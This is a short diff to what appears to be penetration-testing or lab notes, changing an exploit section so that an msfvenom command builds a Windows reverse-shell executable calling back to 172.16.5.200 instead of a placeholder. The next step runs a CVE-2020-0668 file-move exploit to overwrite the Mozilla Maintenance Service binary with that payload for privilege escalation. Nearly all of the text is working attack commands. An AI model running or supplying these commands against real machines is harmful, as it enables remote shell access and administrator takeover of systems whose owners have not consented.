@@ -148,7 +148,7 @@ net localgroup administrators
 ### EXPLOIT
 ```cmd
 # 1. Generate malicious payload
-msfvenom -p windows/x64/shell_reverse_tcp LHOST=<ATTACKER_IP> LPORT=4444 -f exe > malicious.exe
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=172.16.5.200 LPORT=4444 -f exe > malicious.exe
 
 # 2. Execute the file move exploit to overwrite the service binary
 CVE-2020-0668.exe C:\temp\malicious.exe "C:\Program Files (x86)\Mozilla Maintenance Service\maintenanceservice.exe"
